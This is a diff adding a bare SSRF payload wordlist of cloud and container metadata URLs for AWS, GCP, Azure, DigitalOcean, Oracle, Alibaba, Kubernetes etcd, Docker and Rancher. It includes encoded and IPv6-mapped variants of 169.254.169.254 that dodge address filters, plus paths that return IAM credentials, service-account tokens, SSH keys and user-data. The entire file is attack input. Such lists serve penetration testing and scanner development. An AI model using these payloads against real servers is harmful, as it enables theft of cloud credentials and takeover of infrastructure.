@@ -1,0 +1,64 @@
+# AWS (Amazon Web Services)
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/api/token
+http://[fd00:ec2::254]/latest/meta-data/
+http://instance-data
+http://169.254.169.254.nip.io/
+http://425.510.425.510
+http://2852039166
+http://7147006462
+http://0xA9.0xFE.0xA9.0xFE
+http://0xA9FEA9FE
+http://0x41414141A9FEA9FE
+http://0251.0376.0251.0376
+http://0251.00376.000251.0000376
+http://0251.254.169.254
+http://[::ffff:a9fe:a9fe]
+http://[0:0:0:0:0:ffff:a9fe:a9fe]
+http://[0:0:0:0:0:ffff:169.254.169.254]
+http://169.254.169.254/latest/meta-data/iam/security-credentials
+http://169.254.169.254/latest/user-data
+http://169.254.169.254/latest/meta-data/ami-id
+http://169.254.169.254/latest/meta-data/reservation-id
+http://169.254.169.254/latest/meta-data/hostname
+http://169.254.169.254/latest/meta-data/public-keys/0/openssh-key
+http://169.254.169.254/latest/dynamic/instance-identity/document
+
+# AWS ECS
+http://169.254.170.2/v2/credentials/
+
+# Google Cloud Platform (GCP)
+http://metadata.google.internal/computeMetadata/v1/
+http://metadata.google.internal/computeMetadata/v1/instance/hostname
+http://metadata.google.internal/computeMetadata/v1/instance/id
+http://metadata.google.internal/computeMetadata/v1/project/project-id
+http://metadata.google.internal/computeMetadata/v1/instance/disks/?recursive=true
+http://metadata.google.internal/computeMetadata/v1beta1/
+http://metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token
+http://metadata.google.internal/computeMetadata/v1beta1/project/attributes/ssh-keys?alt=json
+
+# DigitalOcean
+http://169.254.169.254/metadata/v1/id
+http://169.254.169.254/metadata/v1.json
+http://169.254.169.254/metadata/v1/user-data
+
+# Azure
+http://169.254.169.254/metadata/instance?api-version=2017-04-02
+http://169.254.169.254/metadata/instance/network/interface/0/ipv4/ipAddress/0/publicIpAddress?api-version=2017-04-02&format=text
+
+# Oracle Cloud
+http://192.0.0.192/latest/
+http://192.0.0.192/latest/user-data/
+
+# Alibaba Cloud
+http://100.100.100.200/latest/meta-data/
+
+# Kubernetes
+http://127.0.0.1:2379/version
+http://127.0.0.1:2379/v2/keys/?recursive=true
+
+# Docker
+http://127.0.0.1:2375/v1.24/containers/json
+
+# Rancher
+http://rancher-metadata/latest/meta-data
